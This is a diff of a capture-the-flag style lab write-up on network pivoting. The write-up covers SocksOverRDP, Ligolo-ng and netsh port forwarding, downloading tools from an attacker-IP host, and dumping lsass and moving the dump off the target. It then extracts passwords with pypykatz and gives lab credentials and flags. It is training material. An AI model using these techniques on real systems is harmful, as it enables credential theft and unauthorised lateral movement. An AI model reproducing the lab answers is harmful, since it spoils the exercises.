 ![Figure 27.2 — Lab execution and output verification (Page 27)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p027_02.jpg)
-*_Figure 27.2 — Lab execution and output verification (Page 27)_*
+*Figure 27.2 — Lab execution and output verification (Page 27)*
 
 ![Figure 27.3 — Lab execution and output verification (Page 27)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p027_03.jpg)
-*_Figure 27.3 — Lab execution and output verification (Page 27)_*
+*Figure 27.3 — Lab execution and output verification (Page 27)*
 
 ![Figure 27.4 — Lab execution and output verification (Page 27)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p027_04.jpg)
-*_Figure 27.4 — Lab execution and output verification (Page 27)_*
+*Figure 27.4 — Lab execution and output verification (Page 27)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -776,19 +816,19 @@ regsvr32.exe SocksOverRDP-Plugin.dll
 
 We get success message.
 
-Next, lets open the Remote Desktop Connection tool ('mstsc.exe'):
+Next, let's open the Remote Desktop Connection tool ('mstsc.exe'):
 
 ![Figure 28.1 — Lab execution and output verification (Page 28)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p028_01.jpg)
-*_Figure 28.1 — Lab execution and output verification (Page 28)_*
+*Figure 28.1 — Lab execution and output verification (Page 28)*
 
 ![Figure 28.2 — Lab execution and output verification (Page 28)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p028_02.jpg)
-*_Figure 28.2 — Lab execution and output verification (Page 28)_*
+*Figure 28.2 — Lab execution and output verification (Page 28)*
 
 ![Figure 28.3 — Lab execution and output verification (Page 28)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p028_03.jpg)
-*_Figure 28.3 — Lab execution and output verification (Page 28)_*
+*Figure 28.3 — Lab execution and output verification (Page 28)*
 
 ![Figure 28.4 — Lab execution and output verification (Page 28)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p028_04.jpg)
-*_Figure 28.4 — Lab execution and output verification (Page 28)_*
+*Figure 28.4 — Lab execution and output verification (Page 28)*
 
 
 And enter the second target IP (from the section's guide) – '172.16.6.155':
@@ -799,16 +839,16 @@ We will be prompted for credentials, we will give the provided credentials
 'victor:pass@123', and select 'yes' for the warning:
 
 ![Figure 29.1 — Lab execution and output verification (Page 29)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p029_01.jpg)
-*_Figure 29.1 — Lab execution and output verification (Page 29)_*
+*Figure 29.1 — Lab execution and output verification (Page 29)*
 
 ![Figure 29.2 — Lab execution and output verification (Page 29)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p029_02.jpg)
-*_Figure 29.2 — Lab execution and output verification (Page 29)_*
+*Figure 29.2 — Lab execution and output verification (Page 29)*
 
 ![Figure 29.3 — Lab execution and output verification (Page 29)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p029_03.jpg)
-*_Figure 29.3 — Lab execution and output verification (Page 29)_*
+*Figure 29.3 — Lab execution and output verification (Page 29)*
 
 ![Figure 29.4 — Lab execution and output verification (Page 29)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p029_04.jpg)
-*_Figure 29.4 — Lab execution and output verification (Page 29)_*
+*Figure 29.4 — Lab execution and output verification (Page 29)*
 
 
 And here we are (target machine 2):
@@ -820,7 +860,7 @@ to transfer it to the second target machine.
 For that we will download to the pwnbox 'server.exe' (exe version of the
 'python -m http.server' command)
 (it will download a zip, unzip it, enter the extracted directory – 'server.exe' is in
-it. (I also copied the file to '~' (user's home directory) for convience)).
+it. (I also copied the file to '~' (user's home directory) for convenience)).
 
 We need to get 'server.exe' from the pwnbox to the first target machine:
 ```bash
@@ -836,13 +876,13 @@ Observe that the path is the 'SocksOverRDP-x64' path, as we will need the
 'server.exe' and 'SocksOverRDP-Server.exe' be in the same folder:
 
 ![Figure 30.1 — Lab execution and output verification (Page 30)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p030_01.jpg)
-*_Figure 30.1 — Lab execution and output verification (Page 30)_*
+*Figure 30.1 — Lab execution and output verification (Page 30)*
 
 ![Figure 30.2 — Lab execution and output verification (Page 30)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p030_02.jpg)
-*_Figure 30.2 — Lab execution and output verification (Page 30)_*
+*Figure 30.2 — Lab execution and output verification (Page 30)*
 
 
-First lets check the first target machine IP on the internal network:
+First let's check the first target machine IP on the internal network:
 
 That would be '172.16.5.150'.
 
@@ -850,13 +890,12 @@ Now its time to run the server.exe:
 .\server.exe
 It will run on default port 8000
 
-And lets go the second target machine to download the 'SocksOverRDP-
+And let's go the second target machine to download the 'SocksOverRDP-
 Server.exe'.
-Lets open powershell on victor's Documents folder, and download the
+Let's open powershell on victor's Documents folder, and download the
 executable:
 ```bash
-iwr -uri http://172.16.5.150:8000/SocksOverRDP-Server.exe -
-outfile SocksOverRDP-Server.exe
+iwr -uri http://172.16.5.150:8000/SocksOverRDP-Server.exe -outfile SocksOverRDP-Server.exe
 ```
 
 *do notice the port here is 800, the default port for server.exe. *
@@ -864,24 +903,27 @@ When downloaded – we run the SocksOverRDP-Server.exe:
 .\SocksOverRDP-Server.exe
 
 ![Figure 31.1 — Lab execution and output verification (Page 31)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p031_01.jpg)
-*_Figure 31.1 — Lab execution and output verification (Page 31)_*
+*Figure 31.1 — Lab execution and output verification (Page 31)*
 
 ![Figure 31.2 — Lab execution and output verification (Page 31)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p031_02.jpg)
-*_Figure 31.2 — Lab execution and output verification (Page 31)_*
+*Figure 31.2 — Lab execution and output verification (Page 31)*
 
 ![Figure 31.3 — Lab execution and output verification (Page 31)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p031_03.jpg)
-*_Figure 31.3 — Lab execution and output verification (Page 31)_*
+*Figure 31.3 — Lab execution and output verification (Page 31)*
 
 ![Figure 31.4 — Lab execution and output verification (Page 31)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p031_04.jpg)
-*_Figure 31.4 — Lab execution and output verification (Page 31)_*
+*Figure 31.4 — Lab execution and output verification (Page 31)*
 
 ![Figure 31.5 — Lab execution and output verification (Page 31)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p031_05.jpg)
-*_Figure 31.5 — Lab execution and output verification (Page 31)_*
+*Figure 31.5 — Lab execution and output verification (Page 31)*
 
 
-Back to target machine one (the original target machine) – lets confirm port
+Back to target machine one (the original target machine) – let's confirm port
 forwarding is in place:
+
+```bash
 netstat -antb | findstr 1080
+```
 
 
 Good, there is port forwarding on port 1080. But we do not yet have direct
@@ -902,13 +944,13 @@ iwr -uri http://<attacker-IP>:8080/ProxifierPE.zip -outfile
 ProxifierPE.zip
 
 ![Figure 32.1 — Lab execution and output verification (Page 32)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p032_01.jpg)
-*_Figure 32.1 — Lab execution and output verification (Page 32)_*
+*Figure 32.1 — Lab execution and output verification (Page 32)*
 
 ![Figure 32.2 — Lab execution and output verification (Page 32)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p032_02.jpg)
-*_Figure 32.2 — Lab execution and output verification (Page 32)_*
+*Figure 32.2 — Lab execution and output verification (Page 32)*
 
 ![Figure 32.3 — Lab execution and output verification (Page 32)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p032_03.jpg)
-*_Figure 32.3 — Lab execution and output verification (Page 32)_*
+*Figure 32.3 — Lab execution and output verification (Page 32)*
 
 
 when done, we extract the zip and open powershell within the extracted
@@ -924,13 +966,13 @@ And the application is opened:
 We go for 'Profile' → 'Proxy Servers…':
 
 ![Figure 33.1 — Lab execution and output verification (Page 33)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p033_01.jpg)
-*_Figure 33.1 — Lab execution and output verification (Page 33)_*
+*Figure 33.1 — Lab execution and output verification (Page 33)*
 
 ![Figure 33.2 — Lab execution and output verification (Page 33)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p033_02.jpg)
-*_Figure 33.2 — Lab execution and output verification (Page 33)_*
+*Figure 33.2 — Lab execution and output verification (Page 33)*
 
 ![Figure 33.3 — Lab execution and output verification (Page 33)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p033_03.jpg)
-*_Figure 33.3 — Lab execution and output verification (Page 33)_*
+*Figure 33.3 — Lab execution and output verification (Page 33)*
 
 
 ****
@@ -938,10 +980,7 @@ From this point forward I tried to establish the rule, and pivot RDP to the targ
 machine 3 but it didn't work, so I got frustrated and simply RDP's to target
 machine 3 from target machine 2 (where this is no pivoting) to obtain the flag…
 Either way I recommend to use 'Ligolo-ng' to establish pivot or double pivot
-(the guide to do it is in 'Attacking Enterprise Networks' writeup, page 100).
-```bash
-Ligolo is far better because not only it allows direct communication to the
-```
+(the guide to do it is in 'Attacking Enterprise Networks' writeup, page 100). Ligolo is far better because not only it allows direct communication to the
 target machine 3 from target machine 1, but from even the pwnbox (which is
 another layer).
 ****
@@ -957,7 +996,7 @@ another layer).
 #### Technical Methodology & Exploit Execution:
 
 we are provided with a target machine but with no provided way to
-access it. We are only told that there is webshell in the target machine. Lets
+access it. We are only told that there is webshell in the target machine. Let's
 start nmap to see what OS it is and what services it runs:
 ```bash
 nmap <target-IP> -sV
@@ -965,15 +1004,15 @@ nmap <target-IP> -sV
 
 
 As we are told that there is a webshell in the target machine, that must be in
-the http port (80) – lets access it with the browser:
+the http port (80) – let's access it with the browser:
 
-Lets 'ls' the home directory to see what user we have on the system:
+Let's 'ls' the home directory to see what user we have on the system:
 
 ![Figure 35.1 — Lab execution and output verification (Page 35)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p035_01.jpg)
-*_Figure 35.1 — Lab execution and output verification (Page 35)_*
+*Figure 35.1 — Lab execution and output verification (Page 35)*
 
 ![Figure 35.2 — Lab execution and output verification (Page 35)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p035_02.jpg)
-*_Figure 35.2 — Lab execution and output verification (Page 35)_*
+*Figure 35.2 — Lab execution and output verification (Page 35)*
 
 
 > **Lab Question (Page 36)**: Submit the credentials found in the user's home directory. (Format: user:password)
@@ -983,19 +1022,19 @@ Lets 'ls' the home directory to see what user we have on the system:
 
 #### Technical Methodology & Exploit Execution:
 
-lets open the second file found in the previous question:
+let's open the second file found in the previous question:
 ```bash
 cat /home/webadmin/for-admin-eyes-only
 ```
 
 ![Figure 36.1 — Lab execution and output verification (Page 36)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p036_01.png)
-*_Figure 36.1 — Lab execution and output verification (Page 36)_*
+*Figure 36.1 — Lab execution and output verification (Page 36)*
 
 ![Figure 36.2 — Lab execution and output verification (Page 36)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p036_02.png)
-*_Figure 36.2 — Lab execution and output verification (Page 36)_*
+*Figure 36.2 — Lab execution and output verification (Page 36)*
 
 ![Figure 36.3 — Lab execution and output verification (Page 36)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p036_03.png)
-*_Figure 36.3 — Lab execution and output verification (Page 36)_*
+*Figure 36.3 — Lab execution and output verification (Page 36)*
 
 
 > **Lab Question (Page 37)**: Enumerate the internal network and discover another active host. Submit the IP address of that host as the answer.
@@ -1005,9 +1044,9 @@ cat /home/webadmin/for-admin-eyes-only
 
 #### Technical Methodology & Exploit Execution:
 
-lets start by using the found 'id_rsa' to ssh login to 'webmaster'.
+let's start by using the found 'id_rsa' to ssh login to 'webmaster'.
 For convenience, it can be downloaded here.
-Anyway lets paste the file's content within a file called 'id_rsa' in the pwnbox,
+Anyway let's paste the file's content within a file called 'id_rsa' in the pwnbox,
 and set its permissions mode to 600 (only file's owner can read):
 ```bash
 echo '<file's content>' > id_rsa
@@ -1021,17 +1060,17 @@ ssh -i id_rsa webmaster@<target-IP>
 
 
 We are in.
-First lets confirm our target network address
+First let's confirm our target network address
 route -n
 
 ![Figure 37.1 — Lab execution and output verification (Page 37)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p037_01.jpg)
-*_Figure 37.1 — Lab execution and output verification (Page 37)_*
+*Figure 37.1 — Lab execution and output verification (Page 37)*
 
 ![Figure 37.2 — Lab execution and output verification (Page 37)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p037_02.jpg)
-*_Figure 37.2 — Lab execution and output verification (Page 37)_*
+*Figure 37.2 — Lab execution and output verification (Page 37)*
 
 ![Figure 37.3 — Lab execution and output verification (Page 37)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p037_03.jpg)
-*_Figure 37.3 — Lab execution and output verification (Page 37)_*
+*Figure 37.3 — Lab execution and output verification (Page 37)*
 
 
 > **Lab Question (Page 38)**: Use the information you gathered to pivot to the discovered host. Submit the contents of C:\Flag.txt as the answer.
@@ -1053,20 +1092,20 @@ From this point forward we assume there is a working pivoting from the
 pwnbox to target machine 2.
 
 ![Figure 38.1 — Lab execution and output verification (Page 38)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p038_01.jpg)
-*_Figure 38.1 — Lab execution and output verification (Page 38)_*
+*Figure 38.1 — Lab execution and output verification (Page 38)*
 
 ![Figure 38.2 — Lab execution and output verification (Page 38)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p038_02.jpg)
-*_Figure 38.2 — Lab execution and output verification (Page 38)_*
+*Figure 38.2 — Lab execution and output verification (Page 38)*
 
 
 Once the Ligolo is set and direct connection to the '172.16.5.35' is established
-– lets run nmap scan on it:
+– let's run nmap scan on it:
 ```bash
 nmap 172.16.5.35 -sV
 ```
 
 
-There are several running services on the machine, lets try the RDP , with the
+There are several running services on the machine, let's try the RDP , with the
 credentials found
 Running more thorough scan on the service:
 ```bash
@@ -1075,30 +1114,29 @@ nmap 172.16.5.35 -sV -A -p 3389
 
 
 We can determine the hostname of the machine is 'PIVOT-SRV01', which seems
-similar enough to 'server01', so lets RDP to the machine with the credentials
+similar enough to 'server01', so let's RDP to the machine with the credentials
 found in the 'for-admin-eyes-only' file – 'mlefay:Plain Human work!'
 
 ![Figure 39.1 — Lab execution and output verification (Page 39)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p039_01.jpg)
-*_Figure 39.1 — Lab execution and output verification (Page 39)_*
+*Figure 39.1 — Lab execution and output verification (Page 39)*
 
 ![Figure 39.2 — Lab execution and output verification (Page 39)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p039_02.png)
-*_Figure 39.2 — Lab execution and output verification (Page 39)_*
+*Figure 39.2 — Lab execution and output verification (Page 39)*
 
 
 ```bash
-xfreerdp /v:172.16.5.35 /u:mlefay /p:'Plain Human work!'
-/dynamic-resolution
+xfreerdp /v:172.16.5.35 /u:mlefay /p:'Plain Human work!' /dynamic-resolution
 ```
 
 
 We are in!
-Lets obtain the flag from 'C:\Flag.txt':
+Let's obtain the flag from 'C:\Flag.txt':
 
 ![Figure 40.1 — Lab execution and output verification (Page 40)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p040_01.jpg)
-*_Figure 40.1 — Lab execution and output verification (Page 40)_*
+*Figure 40.1 — Lab execution and output verification (Page 40)*
 
 ![Figure 40.2 — Lab execution and output verification (Page 40)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p040_02.jpg)
-*_Figure 40.2 — Lab execution and output verification (Page 40)_*
+*Figure 40.2 — Lab execution and output verification (Page 40)*
 
 
 > **Lab Question (Page 41)**: In previous pentests against Inlanefreight, we have seen that they have a bad habit of utilizing accounts with services in a way that exposes the users credentials and the network as a whole. What user is vulnerable?
@@ -1116,23 +1154,23 @@ click on it and 'Create dump file':
 
 And we get this prompt:
 
-Lets go to the directory:
+Let's go to the directory:
 
 ![Figure 41.1 — Lab execution and output verification (Page 41)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p041_01.jpg)
-*_Figure 41.1 — Lab execution and output verification (Page 41)_*
+*Figure 41.1 — Lab execution and output verification (Page 41)*
 
 ![Figure 41.2 — Lab execution and output verification (Page 41)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p041_02.jpg)
-*_Figure 41.2 — Lab execution and output verification (Page 41)_*
+*Figure 41.2 — Lab execution and output verification (Page 41)*
 
 
 Here is the file. We need to get it to the pwnbox for analysis.
-For that we will get a crude python server I made that can handle uploads, lets
+For that we will get a crude python server I made that can handle uploads, let's
 call it 'server.py', and get it to target machine 1:
 ```bash
 scp -i id_rsa server.py webadmin@<target-IP>:~/
 ```
 
-and lets run it on the target machine 1 (which has python3 already installed):
+and let's run it on the target machine 1 (which has python3 already installed):
 ```bash
 python3 server.py
 ```
@@ -1158,20 +1196,20 @@ Uploading the file to target machine 1, with the IP of the internal network
 Upon uploading, we will get the 200 POST code on the server:
 
 ![Figure 42.1 — Lab execution and output verification (Page 42)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p042_01.jpg)
-*_Figure 42.1 — Lab execution and output verification (Page 42)_*
+*Figure 42.1 — Lab execution and output verification (Page 42)*
 
 ![Figure 42.2 — Lab execution and output verification (Page 42)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p042_02.jpg)
-*_Figure 42.2 — Lab execution and output verification (Page 42)_*
+*Figure 42.2 — Lab execution and output verification (Page 42)*
 
 
-And file uploaded sucsessfully on the client:
+And file uploaded successfully on the client:
 
 * *
 
 
 And now 'lsass.DMP is on the target machine 1.
-Lets get it to the pwnbox.
-Lets run the normal python server in the target machine 1:
+Let's get it to the pwnbox.
+Let's run the normal python server in the target machine 1:
 ```bash
 python3 -m http.server 8080
 ```
@@ -1182,23 +1220,26 @@ wget http://<target-IP>:8080/lsass.DMP
 ```
 
 ![Figure 43.1 — Lab execution and output verification (Page 43)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p043_01.jpg)
-*_Figure 43.1 — Lab execution and output verification (Page 43)_*
+*Figure 43.1 — Lab execution and output verification (Page 43)*
 
 ![Figure 43.2 — Lab execution and output verification (Page 43)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p043_02.jpg)
-*_Figure 43.2 — Lab execution and output verification (Page 43)_*
+*Figure 43.2 — Lab execution and output verification (Page 43)*
 
 ![Figure 43.3 — Lab execution and output verification (Page 43)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p043_03.png)
-*_Figure 43.3 — Lab execution and output verification (Page 43)_*
+*Figure 43.3 — Lab execution and output verification (Page 43)*
 
 ![Figure 43.4 — Lab execution and output verification (Page 43)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p043_04.jpg)
-*_Figure 43.4 — Lab execution and output verification (Page 43)_*
+*Figure 43.4 — Lab execution and output verification (Page 43)*
 
 
 The lsass.DMP in on the pwnbox.
 Now to analyse it, we will install the tool 'pypykatz' using pip3:
-pip3 install pypykatz
 
-and when installed, lets analyze the lsass content with the tool, the output size
+```bash
+pip3 install pypykatz
+```
+
+and when installed, let's analyze the lsass content with the tool, the output size
 may be overwhelming, so we will grep for 'Password'
 pypykatz lsa minidump lsass.DMP | grep Password
 
@@ -1217,13 +1258,13 @@ for every occurrences of the password – we print it and the 2 lines above it (
 2'):
 
 ![Figure 44.1 — Lab execution and output verification (Page 44)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p044_01.jpg)
-*_Figure 44.1 — Lab execution and output verification (Page 44)_*
+*Figure 44.1 — Lab execution and output verification (Page 44)*
 
 ![Figure 44.2 — Lab execution and output verification (Page 44)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p044_02.jpg)
-*_Figure 44.2 — Lab execution and output verification (Page 44)_*
+*Figure 44.2 — Lab execution and output verification (Page 44)*
 
 ![Figure 44.3 — Lab execution and output verification (Page 44)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p044_03.jpg)
-*_Figure 44.3 — Lab execution and output verification (Page 44)_*
+*Figure 44.3 — Lab execution and output verification (Page 44)*
 
 
 > **Lab Question (Page 45)**: For your next hop enumerate the networks and then utilize a common remote access solution to pivot. Submit the C:\Flag.txt located on the workstation.
@@ -1237,7 +1278,7 @@ running 'ipconfig' on the target machine 2:
 
 Reveals a second internal network '172.16.6.0', which currently is unreachable
 from either the pwnbox or the first target machine. we will have to change it.
-First lets use the target machine 2 to network scan the '172.16.6.0' network,
+First let's use the target machine 2 to network scan the '172.16.6.0' network,
 we will use the powershell script:
 $subnet = "172.16.6."
 $activeHosts = @()
@@ -1256,7 +1297,7 @@ Write-Host "`nActive hosts:"
 $activeHosts
 
 ![Figure 45.1 — Lab execution and output verification (Page 45)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p045_01.jpg)
-*_Figure 45.1 — Lab execution and output verification (Page 45)_*
+*Figure 45.1 — Lab execution and output verification (Page 45)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -1264,7 +1305,7 @@ $activeHosts
 netsh.exe interface portproxy show v4tov4
 
 
-The port forwading rule is established. Now we can RDP connect to 172.16.6.25
+The port forwarding rule is established. Now we can RDP connect to 172.16.6.25
 from the pwnbox (as we already have established forwarding from the pwnbox
 to 172.16.5.35 + the port forwarding in 172.16.5.35 – combined we have pivot
 from the pwnbox to 172.16.6.25).
@@ -1275,36 +1316,36 @@ Unmasked!' /dynamic-resolution
 ```
 
 ![Figure 46.1 — Lab execution and output verification (Page 46)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p046_01.jpg)
-*_Figure 46.1 — Lab execution and output verification (Page 46)_*
+*Figure 46.1 — Lab execution and output verification (Page 46)*
 
 ![Figure 46.2 — Lab execution and output verification (Page 46)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p046_02.jpg)
-*_Figure 46.2 — Lab execution and output verification (Page 46)_*
+*Figure 46.2 — Lab execution and output verification (Page 46)*
 
 
-> **Lab Question (Page 47)**: we are in! lets get the flag from 'C:\Flag.txt' Question: Submit the contents of C:\Flag.txt located on the Domain Controller.
+> **Lab Question (Page 47)**: we are in! let's get the flag from 'C:\Flag.txt' Question: Submit the contents of C:\Flag.txt located on the Domain Controller.
 >
 > **Flag / Answer**: `3nd-0xf-Th3-R@inbow!`
 {: .prompt-info }
 
 #### Technical Methodology & Exploit Execution:
 
-on '172.16.5.25' – lets open powershell (or cmd) and enter
+on '172.16.5.25' – let's open powershell (or cmd) and enter
 ipconfig
 
 ![Figure 47.1 — Lab execution and output verification (Page 47)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p047_01.jpg)
-*_Figure 47.1 — Lab execution and output verification (Page 47)_*
+*Figure 47.1 — Lab execution and output verification (Page 47)*
 
 ![Figure 47.2 — Lab execution and output verification (Page 47)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p047_02.jpg)
-*_Figure 47.2 — Lab execution and output verification (Page 47)_*
+*Figure 47.2 — Lab execution and output verification (Page 47)*
 
 ![Figure 47.3 — Lab execution and output verification (Page 47)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p047_03.jpg)
-*_Figure 47.3 — Lab execution and output verification (Page 47)_*
+*Figure 47.3 — Lab execution and output verification (Page 47)*
 
 
 We have a THIRD internal network – 172.16.10.x where the target machine 3
 (172.16.6.25) IP there is 172.16.10.25.
 
-(lets rehearse what we have so far) – pwnbox, target machine 1 (10.129.x.x) on
+(let's rehearse what we have so far) – pwnbox, target machine 1 (10.129.x.x) on
 the default network.
 Then target machine 1 in the first internal network 1 172.16.5.x – where its IP
 there is 172.16.5.15.
@@ -1323,16 +1364,16 @@ In the target machine 3 (that we had just obtained RDP to), open the file
 explorer, and go to 'This PC':
 
 ![Figure 48.1 — Lab execution and output verification (Page 48)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p048_01.jpg)
-*_Figure 48.1 — Lab execution and output verification (Page 48)_*
+*Figure 48.1 — Lab execution and output verification (Page 48)*
 
 
-There is this 'Z:' Network Drive of 'AuromateDCAdmin', lets open it:
+There is this 'Z:' Network Drive of 'AuromateDCAdmin', let's open it:
 
 
 We have the flag right on the drive.
 
 ![Figure 49.1 — Lab execution and output verification (Page 49)](/assets/images/posts/htb-academy/pivoting-tunneling-and-port-forwarding/p049_01.jpg)
-*_Figure 49.1 — Lab execution and output verification (Page 49)_*
+*Figure 49.1 — Lab execution and output verification (Page 49)*
 
 
 ---
